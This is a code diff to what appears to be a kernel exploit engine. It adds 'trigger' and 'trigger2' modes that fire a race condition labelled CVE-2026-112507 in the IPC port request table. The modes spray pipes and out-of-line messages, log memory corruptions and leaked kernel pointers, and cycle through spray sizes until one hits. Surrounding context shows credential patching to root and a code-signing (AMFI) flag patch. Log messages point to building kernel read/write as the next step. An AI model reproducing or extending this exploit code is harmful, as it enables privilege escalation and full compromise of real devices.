@@ -12,6 +12,7 @@
  * there and nowhere else.
  */
 #include "Engine.h"
+#include "Trigger.h"
 
 #include <dlfcn.h>
 #include <errno.h>
@@ -213,9 +214,19 @@ static int sweep_once(struct canary_pool *pool, uint8_t *buf, size_t len) {
     (void)pool;
     (void)buf;
     (void)len;
-    /* [CVE-2026-112507] trigger — lands here once the 27.1.1 -> 27.2 diff
-     * names the call. Until then the sweep below is the search. */
-    return 0;
+    /* [CVE-2026-112507] trigger — IPC port request-table stale-index race.
+     * Fires the race once per sweep to check for pipe reclamation. */
+    trigger_result tres;
+    int rc = trigger_fire(&tres);
+    if (rc > 0) {
+        logf_("TRIGGER: result=%d corruptions=%d pipe=%d off=%d val=0x%llx",
+              tres.result, tres.corruptions, tres.corrupted_pipe_idx,
+              tres.corrupted_offset, (unsigned long long)tres.corrupted_value);
+        if (tres.leaked_ptr)
+            logf_("TRIGGER: kernel pointer leak: 0x%llx",
+                  (unsigned long long)tres.leaked_ptr);
+    }
+    return rc;
 }
 
 static int run_sweep(int use_canary) {
@@ -463,6 +474,101 @@ int eng_run(const char *mode) {
         logf_("cred 0x%llx patched, uid=%d", (unsigned long long)cred, getuid());
         if (amfi_patch(k, &g_offsets, base)) logf_("amfi flag set");
         return getuid() == 0 ? 0 : 1;
+    }
+    if (strcmp(mode, "trigger") == 0) {
+        if (!parsed || !os_is_vulnerable(a, b, c)) {
+            logf_("refusing: kernel %s not in vulnerable range", rel);
+            return 1;
+        }
+        logf_("CVE-2026-112507 trigger on %s", rel);
+        logf_("IPC port request-table stale-index race");
+
+        trigger_cfg tcfg;
+        trigger_defaults(&tcfg);
+        trigger_init(&tcfg);
+
+        logf_("running trigger: %d workers × %d depth × %d waves",
+              tcfg.workers, tcfg.depth, tcfg.waves);
+        logf_("spray: %d pipes × %d bytes + %d OOL",
+              tcfg.spray_pipes, tcfg.spray_size, tcfg.ool_spray_n);
+
+        trigger_result tres;
+        int rc = trigger_fire(&tres);
+
+        logf_("--- trigger result ---");
+        logf_("waves: %d/%d", tres.waves_done, tcfg.waves);
+        logf_("corruptions: %d", tres.corruptions);
+        logf_("result code: %d", tres.result);
+
+        if (tres.corruptions > 0) {
+            logf_("PIPE HIT: idx=%d offset=%d value=0x%llx",
+                  tres.corrupted_pipe_idx, tres.corrupted_offset,
+                  (unsigned long long)tres.corrupted_value);
+        }
+        if (tres.leaked_ptr) {
+            logf_("KERNEL POINTER: 0x%llx", (unsigned long long)tres.leaked_ptr);
+        }
+        if (tres.kern_error_count > 0) {
+            logf_("kernel errors (%d unique):", tres.kern_error_count);
+            for (int i = 0; i < tres.kern_error_count && i < 8; i++)
+                logf_("  0x%x", tres.kern_errors[i]);
+        }
+
+        /* Append trigger's own log */
+        const char *tlog = trigger_last_log();
+        if (tlog && tlog[0]) logf_("--- trigger log ---\n%s", tlog);
+
+        trigger_cleanup();
+
+        if (rc == TRG_PIPE_HIT || rc == TRG_OOL_HIT || rc == TRG_LEAK) {
+            logf_("SUCCESS — corruption achieved. next: analyze pattern, build R/W");
+        } else if (rc == TRG_TIMEOUT) {
+            logf_("TIMEOUT — no corruption in %.0fs. try: more waves or different spray size", tcfg.seconds);
+        } else {
+            logf_("NO HIT — zones may not overlap. try: different spray_size (512, 2048, 4096)");
+        }
+        return rc > 0 ? 0 : 1;
+    }
+    if (strcmp(mode, "trigger2") == 0) {
+        /* Variant: smaller spray size for different kalloc zone */
+        if (!parsed || !os_is_vulnerable(a, b, c)) {
+            logf_("refusing: kernel %s not in vulnerable range", rel);
+            return 1;
+        }
+        logf_("trigger2: alternate spray sizes on %s", rel);
+
+        int sizes[] = { 256, 512, 2048, 4096 };
+        int nsizes  = sizeof(sizes) / sizeof(sizes[0]);
+
+        for (int s = 0; s < nsizes; s++) {
+            logf_("--- spray_size = %d ---", sizes[s]);
+            trigger_cfg tcfg;
+            trigger_defaults(&tcfg);
+            tcfg.spray_size  = sizes[s];
+            tcfg.waves       = 50;   /* fewer waves per size */
+            tcfg.seconds     = 8.0f;
+            trigger_init(&tcfg);
+
+            trigger_result tres;
+            int rc = trigger_fire(&tres);
+
+            logf_("  waves=%d corruptions=%d result=%d",
+                  tres.waves_done, tres.corruptions, tres.result);
+            if (tres.corruptions > 0) {
+                logf_("  HIT at size=%d idx=%d off=%d val=0x%llx",
+                      sizes[s], tres.corrupted_pipe_idx,
+                      tres.corrupted_offset,
+                      (unsigned long long)tres.corrupted_value);
+            }
+            trigger_cleanup();
+
+            if (rc > 0) {
+                logf_("FOUND: spray_size=%d works", sizes[s]);
+                return 0;
+            }
+        }
+        logf_("no hit at any spray size — request table may be in kalloc_type");
+        return 1;
     }
     logf_("unknown mode: %s", mode);
     return 2;
